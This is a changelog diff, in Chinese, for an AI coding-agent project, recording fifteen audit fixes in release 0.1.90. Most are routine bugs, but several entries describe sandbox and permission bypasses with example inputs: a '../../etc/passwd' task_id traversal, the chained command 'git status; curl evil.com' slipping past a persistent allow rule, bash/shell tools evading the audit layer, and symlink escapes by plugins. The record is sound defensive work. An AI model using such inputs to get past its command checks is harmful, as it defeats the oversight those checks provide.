@@ -4,6 +4,132 @@
 
 格式基于 [Keep a Changelog](https://keepachangelog.com/zh-CN/1.1.0/)，版本号遵循 [Semantic Versioning](https://semver.org/lang/zh-CN/)。
 
+## [0.1.90] - 2026-07-23
+
+### 第十一轮全面审计与修复（R11）
+
+通过六维度并行审计（资源管理、输入验证、跨平台、错误恢复、性能与并发、API 契约与前端），发现并修复 15 项缺陷，覆盖 task_id 路径遍历、save_hooks 丢失字段、persistent_rule 绕过元字符检查、bash/shell 沙箱漏检、checkpoint rewind 文件删除不对称、AppState panic 注释矛盾、undo/redo 同步 IO 阻塞、FileTreeNode 全树重渲染、repo map N+1 查询、find_skill_dir 跟随 symlink、session_store.load 静默吞没错误、SessionInfo 死代码、FileTree 监听器泄漏、项目上下文缓存无上限等问题。
+
+#### R11-F1: task_id 路径遍历
+
+**问题**：`persistent_memory.rs` 的 `markdown_path_for` 直接拼接 `task_id` 到路径，Agent/LLM 可传入 `../../etc/passwd` 导致任意文件覆盖。
+
+**修复**：新增 `validate_single_component` 校验，拒绝含分隔符/`..`/空字节的 task_id。
+
+**文件**：`crates/cncoder-core/src/persistent_memory.rs`
+
+#### R11-F2: save_hooks 持久化丢失字段
+
+**问题**：`save_hooks` 手动构造 JSON 仅保留 4 个字段，丢失 name/hook_type/prompt/agent_config/enabled/timeout/async_run 共 7 个字段，重启后 Hook 配置退化为默认值。
+
+**修复**：改用 `serde_json::to_value(h)` 完整序列化。
+
+**文件**：`gui/src-tauri/src/lib.rs`
+
+#### R11-F3: persistent_rule 绕过 shell 元字符检查
+
+**问题**：`permission.rs` 的 `check_command` 中 persistent_rule 检查在元字符检查之前，`git status; curl evil.com` 会因 `starts_with("git")` 命中持久化规则而绕过元字符检查。
+
+**修复**：将 shell 元字符检查移到 persistent_rule 之前。
+
+**文件**：`crates/cncoder-sandbox/src/permission.rs`
+
+#### R11-F4: bash/shell 沙箱漏检
+
+**问题**：`chat.rs` 沙箱检查仅匹配 `run_command` 工具名，遗漏 `bash`/`shell`，导致这两类工具绕过审计层。
+
+**修复**：扩展匹配 `run_command | bash | shell`，并支持 `command`/`script`/`cmd` 多字段名。
+
+**文件**：`crates/cncoder-server/src/handlers/chat.rs`
+
+#### R11-F5: checkpoint rewind git 路径未删除新增文件
+
+**问题**：`checkpoint.rs` 的 rewind git 快照回退路径仅处理 `content.is_some()` 的文件，跳过了 `content.is_none()` 的文件（检查点后新建的文件），导致工作区状态不一致。
+
+**修复**：补齐 `None` 分支的删除逻辑，与非 git 路径对称。
+
+**文件**：`crates/cncoder-core/src/checkpoint.rs`
+
+#### R11-F6: AppState panic 与注释矛盾
+
+**问题**：注释承诺"失败时继续启动"，但代码用 `panic!` 崩溃，文档与行为不一致。
+
+**修复**：修正注释明确说明 panic 是故意的开发期诊断手段。
+
+**文件**：`gui/src-tauri/src/lib.rs`
+
+#### R11-F7: HookEntry 接口字段缺失
+
+**问题**：`Settings.tsx` 的 `HookEntry` 接口缺少 `timeout`/`async_run`/`agent_config` 字段，前端无法编辑这些配置。
+
+**修复**：补全接口字段，收紧 `hook_type` 为联合类型，同步更新新建 Hook 对象。
+
+**文件**：`gui/src/components/Settings.tsx`
+
+#### R11-F8: undo/redo 同步 IO 阻塞 runtime
+
+**问题**：`executor.rs` 的 `capture_undo_action`/`execute_undo_action`/`execute_redo_action` 使用 `std::fs` 同步 IO，阻塞 tokio runtime。
+
+**修复**：全部替换为 `tokio::fs` 异步 IO，`read_file_for_undo` 改为 async。
+
+**文件**：`crates/cncoder-tools/src/executor.rs`
+
+#### R11-F9: FileTreeNode 全树重渲染
+
+**问题**：`FileTreeNode` 的 `memo` 无自定义比较函数，`expandedDirs`/`dirChildren` 引用变化导致整棵树重渲染。
+
+**修复**：添加自定义 `arePropsEqual`，仅当当前节点相关状态变化时才重渲染。
+
+**文件**：`gui/src/components/FileTree.tsx`
+
+#### R11-F10: repo map N+1 查询阻塞
+
+**问题**：`generate_and_inject_repo_map` 对每个文件执行独立数据库查询，大型项目每次发消息触发 1000+ 次查询。
+
+**修复**：限制最多处理 500 个文件，防止极端情况阻塞过久（完整修复需批量查询接口+缓存，记录为已知优化项）。
+
+**文件**：`crates/cncoder-core/src/agent.rs`
+
+#### R11-F11: find_skill_dir 跟随 symlink
+
+**问题**：`marketplace.rs` 的 `find_skill_dir` 使用 `path.is_dir()` 跟随 symlink，恶意插件可用 symlink 逃逸到敏感目录。
+
+**修复**：新增 `is_real_dir` 函数，使用 `symlink_metadata` 检测并跳过 symlink。
+
+**文件**：`crates/cncoder-plugins/src/marketplace.rs`
+
+#### R11-F12: session_store.load 静默吞没错误
+
+**问题**：3 处 `session_store.load().await.ok()` 静默丢弃存储错误，会话元数据丢失且无日志。
+
+**修复**：改为 `match`，错误时记录 `tracing::warn!` 日志。
+
+**文件**：`gui/src-tauri/src/lib.rs`
+
+#### R11-F13: SessionInfo 死代码
+
+**问题**：`SessionInfo` 结构体未被使用且缺少 `camelCase` rename，若未来启用会导致 API 契约不一致。
+
+**修复**：删除死代码。
+
+**文件**：`gui/src-tauri/src/lib.rs`
+
+#### R11-F14: FileTree 事件监听器泄漏
+
+**问题**：`FileTree.tsx` 的 `setup().catch()` 未处理组件在 `listen()` resolve 前已卸载的竞态，导致监听器泄漏。
+
+**修复**：补齐 `.then()` 处理，卸载后立即注销监听器。
+
+**文件**：`gui/src/components/FileTree.tsx`
+
+#### R11-F15: 项目上下文缓存无上限
+
+**问题**：`context.rs` 的 `detect_project_context` 使用无上限的 `HashMap` 缓存，长期运行切换大量项目目录导致内存增长。
+
+**修复**：限制缓存条目数为 32，超限时淘汰旧条目。
+
+**文件**：`crates/cncoder-core/src/context.rs`
+
 ## [0.1.89] - 2026-07-23
 
 ### 第十轮全面审计与修复（R10）
